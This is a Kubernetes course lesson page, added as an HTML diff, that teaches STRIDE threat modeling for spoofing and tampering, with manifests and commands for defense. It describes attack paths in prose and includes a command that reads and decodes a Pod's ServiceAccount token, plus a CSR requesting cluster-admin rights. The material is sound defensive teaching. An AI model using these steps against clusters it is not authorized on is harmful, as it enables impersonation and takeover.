@@ -1,0 +1,846 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>05-06 · Threat modeling with STRIDE: spoofing, tampering, repudiation</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+  <style>
+    /* Page colors follow STUDY.md. An attacker has no color of its own: it is gray until a step where the attack works (red). */
+    .formula.rule { font-size: 1.05rem; text-align: left; line-height: 1.6; }
+    .formula.rule .eq { display: block; white-space: normal; margin: 0; }
+    .wire { min-height: 190px; }
+    @media (max-width: 860px) { .wire { min-height: 0; } }
+    .stride-letter { font: 700 1.05rem var(--mono); display: inline-block; min-width: 1.4em; text-align: center; border: 1.5px solid var(--line); border-radius: 6px; margin-right: 6px; }
+  </style>
+  <link rel="manifest" href="../../manifest.webmanifest">
+  <meta name="theme-color" content="#0f1419">
+  <meta name="mobile-web-app-capable" content="yes">
+  <meta name="apple-mobile-web-app-title" content="K8s Lab">
+  <link rel="icon" type="image/svg+xml" href="../../assets/pwa/icon.svg">
+  <link rel="apple-touch-icon" href="../../assets/pwa/apple-touch-icon.png">
+  <link rel="stylesheet" href="../../assets/pwa/pwa.css">
+  <script defer src="../../assets/pwa/pwa.js"></script>
+</head>
+<body>
+<nav class="topbar">
+  <a class="brand" href="../../index.html">K8s Lab</a>
+  <a href="../../index.html#roadmap">Roadmap</a>
+  <a href="../glossary.html">Glossary</a>
+  <a href="05-01-api-request-authn.html">05-01 Request + authN</a>
+  <a href="05-02-rbac.html">05-02 RBAC</a>
+  <a href="05-03-admission-control.html">05-03 Admission</a>
+  <a href="05-04-api-server-rest.html">05-04 REST API</a>
+  <a href="05-05-api-groups-crds.html">05-05 Groups + CRDs</a>
+  <a href="05-06-stride-spoofing-tampering.html">05-06 STRIDE 1</a>
+  <a href="05-07-stride-disclosure-dos.html">05-07 STRIDE 2</a>
+  <a href="05-08-pod-security.html">05-08 Pod security</a>
+  <a href="05-09-supply-chain.html">05-09 Supply chain</a>
+  <a href="05-10-isolation-iam-audit.html">05-10 IAM + audit</a>
+</nav>
+
+<main>
+  <span class="lesson-tag">Module 05 · Lesson 06 · ~60 min</span>
+  <h1>Threat modeling with STRIDE: spoofing, tampering, repudiation</h1>
+  <p class="lede">Lessons <a href="05-01-api-request-authn.html">05-01</a> to <a href="05-05-api-groups-crds.html">05-05</a> showed the API's gates from the inside. Now you stand on the other side: you are the attacker, and you ask <b>"how would I break this cluster?"</b>
+    STRIDE is a checklist of six ways. This lesson teaches the method and walks the first three letters through a cluster: pretending to be someone (<b>S</b>poofing), changing something (<b>T</b>ampering), and denying it afterwards (<b>R</b>epudiation). Each attack is shown working, then blocked.</p>
+
+  <div class="colorkey">
+    <span class="chip c-workload">your workload: the Pod and its container</span>
+    <span class="chip c-spec">desired state: a security setting you write</span>
+    <span class="chip c-actual">actual state: a control that holds, a record that exists</span>
+    <span class="chip c-fail">failure: an attack that works</span>
+    <span class="chip c-plumbing">plumbing: API server, etcd, kubelet, audit agent, log store, and the attacker until an attack works</span>
+  </div>
+  <p class="muted small">Follows the book's chapter 16, "Threat modeling Kubernetes": "Threat modeling", "Spoofing", "Tampering", "Repudiation" and the chapter summary. The other three letters are <a href="05-07-stride-disclosure-dos.html">lesson 05-07</a> (information disclosure, denial of service) and <a href="05-08-pod-security.html">lesson 05-08</a> (elevation of privilege).</p>
+
+  <!-- ─────────────────────────────── 1 -->
+  <h2 id="attack-path">1. See it: three attacks, three controls</h2>
+  <p>One attacker, one cluster. Every red step is an attack that works on a cluster nobody hardened. The step after it adds one control and plays the same attack again.</p>
+  <div class="card">
+    <div id="stride-scene"></div>
+    <p class="muted small">The attacks are this course's own examples of the book's three categories. The controls are the book's: short-lived, audience-bound ServiceAccount tokens and no token where none is needed; a read-only root filesystem; file auditing on nodes; API audit logs shipped to a secure store.
+      One cluster is drawn with one worker node; yours has more.</p>
+  </div>
+  <div class="grid">
+    <div class="card"><h4>Threats chain</h4><p>The book's summary: "one threat can often lead to another". A stolen token (spoofing) lets the attacker change a Deployment (tampering), which runs a privileged Pod (elevation of privilege). Break one link and the chain stops.</p></div>
+    <div class="card"><h4>Prevent, or make evident</h4><p>Some attacks you can block (no token, no write). Some you cannot fully block (someone with root on a node can change files). Then you make them <b>visible</b>: the book's "tamper-proof seal" on a medicine bottle.</p></div>
+    <div class="card"><h4>Defense in depth</h4><p>No single control is trusted alone. Every layer assumes the one before it failed: the token is short-lived <b>and</b> RBAC is narrow <b>and</b> the filesystem is read-only <b>and</b> everything is logged.</p></div>
+  </div>
+
+  <!-- ─────────────────────────────── 2 -->
+  <h2 id="why">2. Real-world why</h2>
+  <div class="grid">
+    <div class="card"><h4>The problem before</h4><p>Security by feature list: "we have TLS and RBAC, so we are fine". Nobody asked what an attacker would actually try, so the gaps were found by attackers first. Fixing after a breach costs far more than thinking before it.</p></div>
+    <div class="card"><h4>Why it was built</h4><p>The book: "Threat modeling is the process of identifying vulnerabilities so you can put measures in place to prevent and mitigate them." STRIDE gives the thinking a structure: six questions you ask of every component and every connection, so that you do not forget a whole class of attack.</p></div>
+    <div class="card"><h4>Where you meet it</h4><p>Design reviews before a cluster goes live, security audits, the Kubernetes project's own third-party audits, compliance work, and every time you add something with privileges: an operator, a CI system with a kubeconfig, a new admission webhook.</p></div>
+  </div>
+
+  <!-- ─────────────────────────────── 3 -->
+  <h2 id="stride">3. STRIDE: the method</h2>
+  <div class="grid">
+    <div class="card comp c-plumbing">
+      <h4>STRIDE <code>a threat model</code></h4>
+      <dl class="q5">
+        <dt>What</dt><dd>Six threat categories, one per letter. For each part of your system you ask all six: can someone do <b>this</b> here?</dd>
+        <dt>Why built</dt><dd>Created at Microsoft in 1999 to make threat finding repeatable. Each letter is the opposite of one security property you want (table below), so six questions cover six properties.</dd>
+        <dt>Where</dt><dd>On a drawing of the system: components, the data they hold, and every arrow between them. In Kubernetes: API server, etcd, kubelet, runtime, Pods, registries, your CI.</dd>
+        <dt>How</dt><dd>1. Draw what you run. 2. For every box and arrow, go through S, T, R, I, D, E. 3. Write down each threat with its attack path. 4. Choose a control: prevent, detect, or accept. 5. Repeat when the system changes.</dd>
+        <dt>Not for</dt><dd>Proof of safety. The book: "no model guarantees to cover all threats." It does not rank threats by likelihood or damage, it does not test anything, and it does not replace patching.</dd>
+      </dl>
+    </div>
+    <div class="card">
+      <h4>Each letter attacks one property</h4>
+      <p>You rely on six things: callers are who they say (authenticity), data is unchanged (integrity), actions can be traced to a person (accountability), secrets stay secret (confidentiality), the system answers (availability), and nobody does more than allowed (authorization).</p>
+      <p>Each STRIDE letter is the attack on one of them. The rule and the matrix below sort any event into its letters.</p>
+    </div>
+  </div>
+  <div class="formula wrap rule" id="stride-rule">
+    <span class="eq"><span class="s-fail" data-sym="threat">threat</span> = an attack on <span class="s-actual" data-sym="prop">one property you rely on</span> → answered by <span class="s-spec" data-sym="ctl">a control</span> that prevents it or makes it evident</span>
+  </div>
+  <p class="muted small">The six property names (authenticity, integrity, …) are standard security vocabulary, not from the book; the book describes each threat in plain words. The matrix in the panel has both.</p>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Letter</th><th>Threat (the book's words)</th><th>Property it attacks</th><th>A Kubernetes attack path</th><th>Main controls</th><th>Lesson</th></tr>
+      <tr><td><span class="stride-letter">S</span>Spoofing</td><td>"pretending to be somebody else with the aim of gaining extra privileges"</td><td>authenticity</td><td>a stolen ServiceAccount token or kubeconfig; a fake kubelet with a wrongly approved certificate</td><td>mTLS with a protected CA, careful CSR approval, short-lived bound tokens, no token where none is needed</td><td>here</td></tr>
+      <tr><td><span class="stride-letter">T</span>Tampering</td><td>"changing something in a malicious way" to cause denial of service or elevation of privilege</td><td>integrity</td><td>editing etcd or a config file on a node; swapping a binary or an image; writing into a running container</td><td>TLS in transit, restricted node and repo access, checksums, signed images, file auditing, read-only root filesystem</td><td>here, <a href="05-09-supply-chain.html">05-09</a></td></tr>
+      <tr><td><span class="stride-letter">R</span>Repudiation</td><td>"creates doubt about something"</td><td>accountability (non-repudiation)</td><td>a shared admin credential; no audit log; a log the attacker can edit</td><td>API audit logs, node audit daemon, logs shipped to a secure central store</td><td>here, <a href="05-10-isolation-iam-audit.html">05-10</a></td></tr>
+      <tr><td><span class="stride-letter">I</span>Information disclosure</td><td>"when sensitive data is leaked"</td><td>confidentiality</td><td>reading Secrets from etcd or its backup; a too-wide RBAC rule</td><td>encryption at rest with keys outside the cluster, least-privilege RBAC, NetworkPolicy</td><td><a href="05-07-stride-disclosure-dos.html">05-07</a></td></tr>
+      <tr><td><span class="stride-letter">D</span>Denial of service</td><td>"making something unavailable"</td><td>availability</td><td>a fork bomb in a Pod; a flood of API requests; etcd without quorum</td><td>requests and limits, quotas, PID limits, API Priority and Fairness, replicas across zones</td><td><a href="05-07-stride-disclosure-dos.html">05-07</a></td></tr>
+      <tr><td><span class="stride-letter">E</span>Elevation of privilege</td><td>"gaining higher access than what is granted"</td><td>authorization</td><td>a privileged container that reaches the node; root in a container plus a kernel bug</td><td>RBAC and the node authorizer, non-root, dropped capabilities, seccomp, Pod Security Admission</td><td><a href="05-07-stride-disclosure-dos.html">05-07</a>, <a href="05-08-pod-security.html">05-08</a></td></tr>
+    </table>
+  </div>
+  <p class="muted small">The book covers each category with "a quick description and then … some of the ways it applies to Kubernetes", and says: "The chapter doesn't try to cover everything. The goal is to give you ideas and get you started."</p>
+
+  <!-- ─────────────────────────────── 4 -->
+  <h2 id="spoofing">4. Spoofing: pretending to be someone else</h2>
+  <p>A cluster is "lots of small components that work together": API server, controller manager, scheduler, cluster store, kubelets, container runtimes. "Each has its own privileges." If an attacker can <b>be</b> one of them, or be you, the attacker has those privileges without breaking anything else.</p>
+
+  <h3 id="mtls">Components prove who they are with certificates (mTLS)</h3>
+  <div class="grid">
+    <div class="card comp c-plumbing">
+      <h4>mutual TLS <code>mTLS</code></h4>
+      <dl class="q5">
+        <dt>What</dt><dd>TLS where <b>both</b> ends show a certificate. The client checks the server's, the server checks the client's.</dd>
+        <dt>Why built</dt><dd>Plain TLS only proves the server. Inside a cluster the API server must also know that the caller really is the kubelet of node 2 and not a process that says so.</dd>
+        <dt>Where</dt><dd>Every control-plane connection: kubelet ↔ API server, API server ↔ etcd, scheduler and controller manager → API server. With a service mesh: Pod ↔ Pod.</dd>
+        <dt>How</dt><dd>One cluster CA signs every component's certificate. A certificate's subject is the identity: <code>CN=system:node:&lt;node&gt;, O=system:nodes</code> for a kubelet (lesson <a href="05-01-api-request-authn.html">05-01</a>).</dd>
+        <dt>Not for</dt><dd>Deciding what the caller may do (that is authorization), or protecting a stolen private key: whoever holds the key <b>is</b> that identity until the certificate expires.</dd>
+      </dl>
+    </div>
+    <div class="card">
+      <h4>The CA is the root of all of it</h4>
+      <p>The book: "mTLS is only as secure as the CA issuing the certificates." Whoever holds the cluster CA's private key can sign a certificate for <b>any</b> identity, including an admin. So:</p>
+      <ul>
+        <li><b>Protect the CA key.</b> On a kubeadm cluster it is a file on every control plane node. Limit who can log in there.</li>
+        <li><b>The default CA is self-signed.</b> "While this is better than nothing, it's not enough for production environments on its own."</li>
+        <li><b>Trust it only inside the cluster.</b> No other system should accept certificates from your Kubernetes CA.</li>
+        <li><b>Two trust paths.</b> The cluster CA for internal systems; a trusted third-party CA for anything external (a public website's certificate, for example).</li>
+      </ul>
+    </div>
+  </div>
+  <pre class="code"><span class="pr">$ </span>podman exec k8s-lab-control-plane ls /etc/kubernetes/pki        <span class="cm"># kind: a node is a container (docker exec with Docker)</span>
+<span class="out">apiserver.crt  apiserver-etcd-client.crt  apiserver-kubelet-client.crt  ca.crt  ca.key  etcd  front-proxy-ca.crt  sa.key  sa.pub  …</span>
+<span class="pr">$ </span>podman exec k8s-lab-control-plane kubeadm certs check-expiration
+<span class="out">CERTIFICATE                EXPIRES                  RESIDUAL TIME   CERTIFICATE AUTHORITY   EXTERNALLY MANAGED
+apiserver                  Dec 02, 2027 10:00 UTC   364d            ca                      no
+apiserver-kubelet-client   Dec 02, 2027 10:00 UTC   364d            ca                      no
+…
+CERTIFICATE AUTHORITY   EXPIRES                  RESIDUAL TIME   EXTERNALLY MANAGED
+ca                      Nov 30, 2036 10:00 UTC   9y              no</span></pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Piece</th><th>What it is</th><th>Good to know</th></tr>
+      <tr><td>ca.crt · ca.key</td><td>the cluster CA: the public certificate everyone trusts, and the private key that signs</td><td><code>ca.key</code> is the most valuable file of the cluster. A managed cloud keeps it out of your reach.</td></tr>
+      <tr><td>apiserver.crt · apiserver-kubelet-client.crt · apiserver-etcd-client.crt</td><td>the API server as a server; the API server as a client of kubelets; as a client of etcd</td><td>Three identities for one program: every direction of every connection has its own certificate.</td></tr>
+      <tr><td>sa.key · sa.pub</td><td>the key pair that signs and checks ServiceAccount tokens</td><td>Not a certificate. Whoever has <code>sa.key</code> can mint a token for any ServiceAccount.</td></tr>
+      <tr><td>kubeadm certs check-expiration</td><td>lists every certificate kubeadm manages, with its expiry</td><td>kubeadm certificates last 1 year, the CA 10 years. <code>kubeadm certs renew all</code> renews them; <code>kubeadm upgrade</code> does it for you.</td></tr>
+    </table>
+  </div>
+  <div class="book-vs"><b>The book; here</b> The book says Kubernetes "makes it easy by automatically rotating certificates" and stops there. More exactly: the <b>kubelet</b> rotates its own client certificate by itself (it asks for a new one through the CertificateSigningRequest API before the old one expires).
+    The <b>control plane's</b> certificates on a kubeadm cluster are renewed when you upgrade (or run <code>kubeadm certs renew</code>); a cluster that is never upgraded stops working after a year. Managed clouds do all of this for you. The listing above is example output.</div>
+
+  <h3 id="csr">Certificate signing requests: the door a spoofer knocks on</h3>
+  <p>The book: keeping the cluster CA internal "requires careful approval of certificate signing requests". A CSR is an API object: someone asks the cluster CA to sign a certificate for a name. <b>Approving it hands out an identity.</b></p>
+  <pre class="code"><span class="pr">$ </span>kubectl get csr
+<span class="out">NAME        AGE   SIGNERNAME                                    REQUESTOR                 REQUESTEDDURATION   CONDITION
+csr-7xk2p   12m   kubernetes.io/kube-apiserver-client-kubelet   system:bootstrap:abcdef   &lt;none&gt;              Approved,Issued
+sky         8s    kubernetes.io/kube-apiserver-client           kubernetes-admin          24h                 Pending</span>
+<span class="pr">$ </span>kubectl get csr sky -o jsonpath='{.spec.request}' | base64 -d | openssl req -noout -subject
+<span class="out">subject=O=system:masters, CN=sky</span>                <span class="cm"># read the subject BEFORE you approve</span>
+<span class="pr">$ </span>kubectl certificate deny sky
+<span class="out">certificatesigningrequest.certificates.k8s.io/sky denied</span></pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Piece</th><th>What it does</th><th>Good to know</th></tr>
+      <tr><td>SIGNERNAME</td><td>which signer is asked. <code>kubernetes.io/kube-apiserver-client</code> = a certificate that logs in to the API server</td><td><code>…-client-kubelet</code> requests of new nodes are approved automatically by the controller manager; all others wait for a human.</td></tr>
+      <tr><td>REQUESTOR</td><td>who created the CSR object</td><td>Not who the certificate is for. The identity is inside the request: its subject.</td></tr>
+      <tr><td>openssl req -noout -subject</td><td>prints the subject of the request: <code>CN</code> = user name, <code>O</code> = groups</td><td>Here: the group <code>system:masters</code>, which bypasses RBAC completely. This request asks for cluster root.</td></tr>
+      <tr><td>kubectl certificate approve | deny NAME</td><td>sets the condition; the controller manager then signs approved requests</td><td>The right to approve is itself an RBAC permission (<code>certificatesigningrequests/approval</code>). Guard it like the CA key. A signed client certificate <b>cannot be revoked</b>: keep them short (<code>spec.expirationSeconds</code>).</td></tr>
+    </table>
+  </div>
+  <p class="muted small">Not in the book beyond the sentence quoted above. Example output. Creating a user with a CSR is in lesson <a href="05-01-api-request-authn.html">05-01</a>.</p>
+
+  <h3 id="pod-identity">Pods have an identity too: the ServiceAccount token</h3>
+  <p>"Every Pod has an associated ServiceAccount that is used to provide an identity for the Pod." The kubelet puts a token for that ServiceAccount into every container, at <code>/var/run/secrets/kubernetes.io/serviceaccount/token</code>. The book's two points:</p>
+  <ol>
+    <li>"The service account token allows access to the API server."</li>
+    <li>"Most Pods probably don't need to access the API server."</li>
+  </ol>
+  <p>So for most Pods the token is only a risk: anyone who gets into the container can read the file and <b>be</b> that ServiceAccount.</p>
+  <div class="book-vs"><b>The book; today</b> The book says the token is mounted "into every Pod as a Secret". That was true up to Kubernetes 1.21. Since 1.22 the kubelet asks the <code>TokenRequest</code> API for a <b>short-lived token that rotates automatically</b> and mounts it as a <b>projected volume</b>, not a Secret.
+    The token is <b>bound</b> to the Pod: delete the Pod and the token is invalid at once. Since 1.24 Kubernetes no longer creates a permanent token Secret for each ServiceAccount.
+    The advice is unchanged: a short-lived token is still a working identity for as long as the attacker can re-read the file.</div>
+
+  <div class="formula wrap rule" id="automount-rule">
+    <span class="eq">a token is mounted unless <span class="s-spec" data-sym="pod">the Pod</span> says no, or <span class="s-spec" data-sym="sa">its ServiceAccount</span> says no and the Pod says nothing; <span class="s-plumbing" data-sym="def">default: yes</span></span>
+  </div>
+
+  <p class="code-label">the book's first manifest: no token for a Pod that never calls the API</p>
+  <pre class="code"><span class="k">apiVersion</span>: v1
+<span class="k">kind</span>: Pod
+<span class="k">metadata</span>:
+  <span class="k">name</span>: service-account-example-pod
+<span class="k">spec</span>:
+  <span class="k">serviceAccountName</span>: some-service-account
+  <span class="k">automountServiceAccountToken</span>: false        <span class="cm"># &lt;&lt;==== This line</span>
+  <span class="cm">&lt;Snip&gt;</span></pre>
+  <p class="code-label">the book's second manifest: the Pod needs a token, so make it narrow ("inspired from the official Kubernetes docs")</p>
+  <pre class="code"><span class="k">apiVersion</span>: v1
+<span class="k">kind</span>: Pod
+<span class="k">metadata</span>:
+  <span class="k">name</span>: nginx
+<span class="k">spec</span>:
+  <span class="k">containers</span>:
+  - <span class="k">image</span>: nginx
+    <span class="k">name</span>: nginx
+    <span class="k">volumeMounts</span>:
+    - <span class="k">mountPath</span>: /var/run/secrets/tokens
+      <span class="k">name</span>: vault-token
+  <span class="k">serviceAccountName</span>: my-pod
+  <span class="k">volumes</span>:
+  - <span class="k">name</span>: vault-token
+    <span class="k">projected</span>:
+      <span class="k">sources</span>:
+      - <span class="k">serviceAccountToken</span>:
+          <span class="k">path</span>: vault-token
+          <span class="k">expirationSeconds</span>: 3600    <span class="cm"># &lt;&lt;==== This line</span>
+          <span class="k">audience</span>: vault            <span class="cm"># &lt;&lt;==== And this one</span></pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Field</th><th>What it does</th><th>Default</th><th>What breaks without it / good to know</th></tr>
+      <tr><td>spec.serviceAccountName</td><td>which ServiceAccount the Pod runs as</td><td><code>default</code> (every Namespace has one)</td><td>The ServiceAccount must exist, or the Pod is rejected. Give each app its own; never grant permissions to <code>default</code>.</td></tr>
+      <tr><td>spec.automountServiceAccountToken: false</td><td>the kubelet mounts no API token into this Pod's containers</td><td>true</td><td>Without it: a readable API credential in every container. With it and an app that <b>does</b> call the API: the app fails to log in (client libraries report that the token file is missing).</td></tr>
+      <tr><td>volumes[].projected.sources[].serviceAccountToken</td><td>asks the kubelet for an <b>extra</b> token, with your settings, as a file in a volume</td><td>none</td><td>It does not replace the default token. Add <code>automountServiceAccountToken: false</code> if this is the only token you want.</td></tr>
+      <tr><td>path: vault-token</td><td>the file name inside the mount: <code>/var/run/secrets/tokens/vault-token</code></td><td>required</td><td></td></tr>
+      <tr><td>expirationSeconds: 3600</td><td>the token is valid for one hour. The kubelet replaces the file before that</td><td>3600; the smallest allowed value is 600</td><td>The app must re-read the file. A stolen copy dies within the hour: a value you set yourself is kept as it is, unlike the automatic default token, which the API server extends to a year (<a href="05-01-api-request-authn.html#token-lifetime">05-01</a>).</td></tr>
+      <tr><td>audience: vault</td><td>the token says "I am meant for <code>vault</code>". Only a receiver that expects this audience accepts it</td><td>the API server's own audience</td><td>Without it, a token given to Vault could be replayed against the Kubernetes API. With it, the API server rejects this token: wrong audience.</td></tr>
+      <tr><td>mountPath: /var/run/secrets/tokens</td><td>where the volume appears in the container</td><td>required</td><td>The default token lives next door, in <code>/var/run/secrets/kubernetes.io/serviceaccount</code>.</td></tr>
+    </table>
+  </div>
+  <pre class="code"><span class="pr">$ </span>kubectl exec nginx -- cat /var/run/secrets/tokens/vault-token | cut -d. -f2 | base64 -d 2&gt;/dev/null
+<span class="out">{"aud":["vault"],"exp":1796209200,"iat":1796205600,"iss":"https://kubernetes.default.svc.cluster.local",
+ "kubernetes.io":{"namespace":"default","pod":{"name":"nginx","uid":"…"},"serviceaccount":{"name":"my-pod","uid":"…"}},
+ "sub":"system:serviceaccount:default:my-pod"}</span>
+<span class="pr">$ </span>kubectl create token my-pod --duration 10m --audience vault      <span class="cm"># the same kind of token, by hand</span></pre>
+  <p class="muted small">Not in the book: looking inside the token. It is a JWT, three base64url parts joined by dots; the middle part is the claims. <code>aud</code> = audience, <code>exp</code> − <code>iat</code> = 3600 seconds, <code>kubernetes.io.pod</code> = the Pod it is bound to, <code>sub</code> = the user name RBAC sees. Example output (base64url without padding makes <code>base64 -d</code> complain at the end; the JSON is printed before that).</p>
+
+  <h3 id="pod-mtls">Pod-to-Pod spoofing</h3>
+  <p>The same question between your own services: how does the payments Pod know that the caller really is the checkout Pod? A Pod IP proves nothing: IPs are recycled within seconds. The book: "Pods can have certificates to authenticate their identity." In practice a <b>service mesh</b> gives every Pod a certificate for its ServiceAccount and does mTLS between Pods for you; or the apps check each other's audience-bound ServiceAccount tokens, as in the manifest above.</p>
+
+  <!-- ─────────────────────────────── 5 -->
+  <h2 id="tampering">5. Tampering: changing something</h2>
+  <p>"Tampering is the act of changing something in a malicious way to cause one of the following: denial of service, elevation of privilege." The book is honest about it: tampering "can be hard to avoid, so a common countermeasure is to make it obvious when something has been tampered with."</p>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Target (the book's list)</th><th>What changing it gives an attacker</th><th>Prevent</th><th>Make evident</th></tr>
+      <tr><td>etcd</td><td>everything: every object of the cluster is rewritten at will, with no API gate in the way</td><td>only the API server may reach it (client certificates, firewall); TLS in transit</td><td>etcd and node access logs</td></tr>
+      <tr><td>config files of the API server, controller manager, scheduler, etcd, kubelet</td><td>switch off authentication, authorization or admission by editing one flag in a static Pod manifest</td><td>restrict who can log in to nodes; restrict the repositories that hold configuration</td><td>a file audit daemon watching those paths</td></tr>
+      <tr><td>container runtime binaries · Kubernetes binaries</td><td>code that runs as root on the node, for every Pod</td><td>"Only perform remote bootstrapping over SSH"; verify SHA-2 checksums of downloads</td><td>a file audit daemon; checksums compared on a schedule</td></tr>
+      <tr><td>container images</td><td>your own app, with the attacker's code inside, deployed by your own pipeline</td><td>restrict who may push to the registry; pin digests; verify signatures (lesson <a href="05-09-supply-chain.html">05-09</a>)</td><td>registry audit logs; signature checks at admission</td></tr>
+      <tr><td>a running container's files</td><td>a web shell or a crypto miner dropped into your app</td><td>read-only root filesystem (below)</td><td>runtime detection tools</td></tr>
+    </table>
+  </div>
+  <div class="grid">
+    <div class="card"><h4>In transit</h4><p>TLS does two jobs: it hides data (confidentiality) and it detects any change on the way (integrity). "TLS is a great tool for protecting against in-transit tampering as it provides built-in integrity guarantees." Every control-plane connection uses it.</p></div>
+    <div class="card"><h4>At rest</h4><p>Files on disks: binaries, config, etcd's data folder, images in a registry. Nothing checks them while they lie there. The book's five measures are the "Prevent" column above: restrict server access, restrict config repositories, bootstrap over SSH, verify checksums, restrict registry access.</p></div>
+    <div class="card"><h4>The seal</h4><p>The book's analogy: over-the-counter drugs have a seal on the bottle. It does not stop anyone from opening it; it makes it obvious. Checksums, signatures and audit logs are your seals.</p></div>
+  </div>
+
+  <h3 id="auditctl">Watching a binary: the book's <code>auditctl</code> rule</h3>
+  <pre class="code"><span class="pr">$ </span>auditctl -w /usr/bin/docker -p wxa -k audit-docker</pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Flag</th><th>What it does</th><th>Good to know</th></tr>
+      <tr><td>auditctl</td><td>the control tool of the Linux audit system (<code>auditd</code>). The kernel itself records the events</td><td>Runs on the <b>node</b> as root, not in the cluster. Rules added this way are lost at reboot; permanent rules go into <code>/etc/audit/rules.d/</code>.</td></tr>
+      <tr><td>-w /usr/bin/docker</td><td><b>w</b>atch this path</td><td>A folder works too: everything below it is watched.</td></tr>
+      <tr><td>-p wxa</td><td>which <b>p</b>ermission uses to record: <code>w</code> = write, <code>x</code> = execute, <code>a</code> = attribute change (owner, mode). <code>r</code> = read also exists</td><td>The book: "audit access to the docker binary … also audits attempts to change the binary's file attributes". <code>x</code> logs every run of it.</td></tr>
+      <tr><td>-k audit-docker</td><td>a <b>k</b>ey: your own label on every event of this rule</td><td>Search with <code>ausearch -k audit-docker</code>.</td></tr>
+    </table>
+  </div>
+  <div class="book-vs"><b>The book; today</b> The book watches <code>/usr/bin/docker</code>. Kubernetes nodes run containers with <b>containerd</b> through the CRI, with no Docker on them (lesson <a href="../01-big-picture/01-02-architecture.html">01-02</a>). The same rule on a node today watches the files that matter there:
+    <pre class="code"><span class="pr">$ </span>auditctl -w /usr/bin/containerd -p wxa -k audit-runtime
+<span class="pr">$ </span>auditctl -w /usr/bin/kubelet -p wxa -k audit-kubelet
+<span class="pr">$ </span>auditctl -w /etc/kubernetes/manifests/ -p wa -k audit-static-pods      <span class="cm"># the control plane's own Pod files</span></pre>
+    The lab does not run these: a kind node is a container that shares your machine's kernel, and audit rules are a setting of that one kernel. Run them on a real node or a virtual machine.</div>
+
+  <h3 id="readonly">Tampering with a running app: a read-only root filesystem</h3>
+  <p>"A good way to prevent a live Pod from being tampered with is setting its filesystems to read-only." An attacker who gets code execution in the container can then not replace your app's files, drop a tool, or leave a script for later.</p>
+  <p class="code-label">the book's readonly-test manifest, as printed</p>
+  <pre class="code"><span class="k">apiVersion</span>: v1
+<span class="k">kind</span>: Pod
+<span class="k">metadata</span>:
+  <span class="k">name</span>: readonly-test
+<span class="k">spec</span>:
+  <span class="k">securityContext</span>:
+    <span class="k">readOnlyRootFilesystem</span>: true   <span class="cm"># &lt;&lt;==== R/O root filesystem</span>
+    <span class="k">allowedHostPaths</span>:              <span class="cm"># &lt;&lt;==== Make anything below</span>
+       - <span class="k">pathPrefix</span>: "/test"       <span class="cm"># &lt;&lt;==== this mount point</span>
+         <span class="k">readOnly</span>: true            <span class="cm"># &lt;&lt;==== read-only (R/O)</span>
+<span class="cm">&lt;Snip&gt;</span></pre>
+  <div class="book-vs"><b>The book; today: this manifest is not valid</b> Two fields are in the wrong place, and the API server refuses the file:
+    <pre class="code"><span class="out">Error from server (BadRequest): error when creating "readonly-test.yml": Pod in version "v1" cannot be handled as a Pod:
+strict decoding error: unknown field "spec.securityContext.allowedHostPaths", unknown field "spec.securityContext.readOnlyRootFilesystem"</span></pre>
+    <ul>
+      <li><code>readOnlyRootFilesystem</code> is a field of a <b>container's</b> <code>securityContext</code>, not of the Pod's. Each container has its own root filesystem, so each one is set on its own.</li>
+      <li><code>allowedHostPaths</code> was never a Pod field. It belonged to <b>PodSecurityPolicy</b>, a cluster-wide policy object that listed which host folders Pods may mount. PodSecurityPolicy was removed in Kubernetes 1.25; Pod Security Admission replaced it (lesson <a href="05-08-pod-security.html">05-08</a>).</li>
+    </ul>
+    The idea is right; the YAML below is how you write it today. Example error text (the wording of strict field validation; not yet run on the course cluster).</div>
+  <p class="code-label">readonly-test.yml, corrected (this course's version, valid on Kubernetes 1.37)</p>
+  <pre class="code"><span class="k">apiVersion</span>: v1
+<span class="k">kind</span>: Pod
+<span class="k">metadata</span>:
+  <span class="k">name</span>: readonly-test
+<span class="k">spec</span>:
+  <span class="k">containers</span>:
+  - <span class="k">name</span>: web
+    <span class="k">image</span>: nginx
+    <span class="k">securityContext</span>:                 <span class="cm"># the CONTAINER's securityContext</span>
+      <span class="k">readOnlyRootFilesystem</span>: true   <span class="cm"># R/O root filesystem</span>
+    <span class="k">volumeMounts</span>:
+    - <span class="k">name</span>: test
+      <span class="k">mountPath</span>: /test
+      <span class="k">readOnly</span>: true                 <span class="cm"># anything below /test is read-only</span>
+    - <span class="k">name</span>: cache                    <span class="cm"># the few places nginx must write</span>
+      <span class="k">mountPath</span>: /var/cache/nginx
+    - <span class="k">name</span>: run
+      <span class="k">mountPath</span>: /var/run
+  <span class="k">volumes</span>:
+  - <span class="k">name</span>: test
+    <span class="k">configMap</span>:
+      <span class="k">name</span>: test-files
+  - <span class="k">name</span>: cache
+    <span class="k">emptyDir</span>: {}
+  - <span class="k">name</span>: run
+    <span class="k">emptyDir</span>: {}</pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Field</th><th>What it does</th><th>Default</th><th>What breaks without it / good to know</th></tr>
+      <tr><td>containers[].securityContext.readOnlyRootFilesystem: true</td><td>the container's own filesystem (the image's layers plus its writable layer) is mounted read-only</td><td>false</td><td>Without it: any process in the container can change any file its user may write. With it: every write outside a volume fails with <code>Read-only file system</code>.</td></tr>
+      <tr><td>volumeMounts[].readOnly: true</td><td>this mount cannot be written through, even if the volume itself is writable</td><td>false</td><td>The working replacement for the book's <code>allowedHostPaths … readOnly</code>. ConfigMap and Secret volumes are read-only already.</td></tr>
+      <tr><td>emptyDir volumes at /var/cache/nginx and /var/run</td><td>small writable folders, empty at start, deleted with the Pod</td><td>none</td><td>Without them nginx cannot start on a read-only root (break-it A). Find an app's write paths by running it once and reading the error.</td></tr>
+      <tr><td>volumes[].configMap.name: test-files</td><td>where <code>/test</code> comes from in this example</td><td></td><td>Any volume type works. A <code>hostPath</code> volume would mount a folder of the <b>node</b>: avoid it (lesson <a href="05-08-pod-security.html">05-08</a>), which is what <code>allowedHostPaths</code> used to police.</td></tr>
+    </table>
+  </div>
